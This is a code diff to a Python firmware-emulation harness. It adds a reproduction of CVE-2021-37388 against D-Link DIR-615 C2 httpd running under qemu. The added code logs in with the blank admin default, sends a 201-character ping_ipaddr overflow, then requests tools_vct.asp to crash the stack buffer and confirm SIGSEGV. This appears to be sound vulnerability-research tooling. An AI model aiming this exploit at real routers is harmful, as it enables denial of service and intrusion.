@@ -45,6 +45,17 @@ SCENARIOS = {
     },
 }
 
+CVE_SCENARIOS = {
+    "cve_2021_37388_ping_ipaddr_overflow": {
+        "cve": "CVE-2021-37388", "function": "get_ping_app_stat",
+        "endpoint": "/ping_response.cgi", "trigger": "/tools_vct.asp",
+        "param": "ping_ipaddr", "length": 201,
+        "note": "POST ping_response stores ping_ipaddr globally; GET tools_vct.asp "
+                "renders CmoGetStatus(ping_result) -> get_ping_app_stat -> "
+                "parse_special_char (200-byte stack strcpy) -> qemu SIGSEGV",
+    },
+}
+
 PROFILE = {
     "name": "D-Link DIR-615 C2 3.03RUB21beta06",
     "httpd_sha256": "2bc18062ab4555d2523c66f32237eed302655a6ebb7273051bf992e3065ec519",
@@ -96,7 +107,7 @@ def _request(host: str, port: int, method: str, path: str,
 
 def _prepare_nvram(root: Path) -> None:
     """Recreate the stock files needed by httpd if a fresh rootfs lacks them."""
-    for rel in ("var/run", "var/tmp", "tmp", "var/log", "var/etc"):
+    for rel in ("var/run", "var/tmp", "tmp", "var/log", "var/etc", "var/misc"):
         (root / rel).mkdir(parents=True, exist_ok=True)
     source = root / "etc" / "nvram.default"
     target = root / "var" / "etc" / "nvram.conf"
@@ -159,16 +170,79 @@ def run_scenario(rootfs, scenario: str, *, host="127.0.0.1", port=80,
         session.stop()
 
 
+def ping_overflow_payload(length: int = 201) -> str:
+    return "A" * length
+
+
+def run_cve_2021_37388(rootfs, *, host="127.0.0.1", port=80,
+                        timeout=8.0, length: int = 201, log=print) -> dict:
+    """Reproduce CVE-2021-37388: ping_response.cgi + tools_vct.asp two-step.
+
+    A 100-char value stays alive; 201 chars (200-byte stack strcpy buffer plus
+    NUL) makes qemu exit -11.  The follow-up GET is essential: ping_response
+    only stores the value; tools_vct.asp renders ping_result and reaches
+    get_ping_app_stat/parse_special_char.
+    """
+    root = Path(rootfs).resolve()
+    _prepare_nvram(root)
+    runtime = dynamic_runner.find_runtime("mips", str(root), str(root / "sbin" / "httpd"))
+    if not runtime:
+        raise RuntimeError("Mango dynamic_runner did not find a MIPS runtime (need root/qemu-mips)")
+    log(f"[dir615c2] runtime={runtime.get('label')} cve=CVE-2021-37388 length={length}")
+    session = dynamic_runner.ServiceSession(
+        runtime, port=port, host=host,
+        capture_log="/tmp/mango-dir615c2-cve-2021-37388.log")
+    started = session.start()
+    if not started:
+        raise RuntimeError(getattr(session, "error", None) or "DIR-615C2 httpd did not start")
+    try:
+        status, body = _request(host, port, "POST", "/login.cgi",
+                                login_form(), timeout)
+        if status != 200 or b"index.asp" not in body:
+            raise RuntimeError("admin/blank login did not return the index.asp redirect")
+        form = urllib.parse.urlencode({
+            "html_response_page": "tools_vct.asp",
+            "html_response_return_page": "tools_vct.asp",
+            "ping_ipaddr": ping_overflow_payload(length), "ping": "ping",
+        })
+        post_status, _ = _request(host, port, "POST", "/ping_response.cgi", form, timeout)
+        get_status, _ = _request(host, port, "GET", "/tools_vct.asp", None, timeout)
+        time.sleep(0.4)
+        proc = getattr(session, "proc", None)
+        exit_code = proc.poll() if proc is not None else None
+        passed = exit_code == -11
+        return {
+            "scenario": "cve_2021_37388_ping_ipaddr_overflow",
+            "cve": "CVE-2021-37388", "function": "get_ping_app_stat",
+            "passed": passed, "status": "crash-confirmed" if passed else "no-hit",
+            "http_post": post_status, "http_get": get_status,
+            "payload_length": length, "exit_code_after": exit_code,
+            "trigger": "POST /ping_response.cgi then GET /tools_vct.asp; "
+                       "CmoGetStatus(ping_result) -> get_ping_app_stat -> "
+                       "parse_special_char 200-byte strcpy",
+            "login": "admin/blank base64 frontend fields",
+        }
+    finally:
+        session.stop()
+
+
 def main(argv=None) -> int:
     parser = argparse.ArgumentParser(description=__doc__)
     parser.add_argument("--rootfs", required=True)
-    parser.add_argument("--scenario", choices=list(SCENARIOS), required=True)
+    parser.add_argument("--scenario", choices=list(SCENARIOS) + list(CVE_SCENARIOS), required=True)
     parser.add_argument("--host", default="127.0.0.1")
     parser.add_argument("--port", type=int, default=80)
     parser.add_argument("--timeout", type=float, default=8.0)
+    parser.add_argument("--length", type=int, default=201,
+                        help="CVE-2021-37388 ping_ipaddr length (default 201)")
     args = parser.parse_args(argv)
-    result = run_scenario(args.rootfs, args.scenario, host=args.host,
-                          port=args.port, timeout=args.timeout)
+    if args.scenario in CVE_SCENARIOS:
+        result = run_cve_2021_37388(args.rootfs, host=args.host,
+                                    port=args.port, timeout=args.timeout,
+                                    length=args.length)
+    else:
+        result = run_scenario(args.rootfs, args.scenario, host=args.host,
+                              port=args.port, timeout=args.timeout)
     print(json.dumps(result, ensure_ascii=False, indent=2))
     return 0 if result["passed"] else 1
 
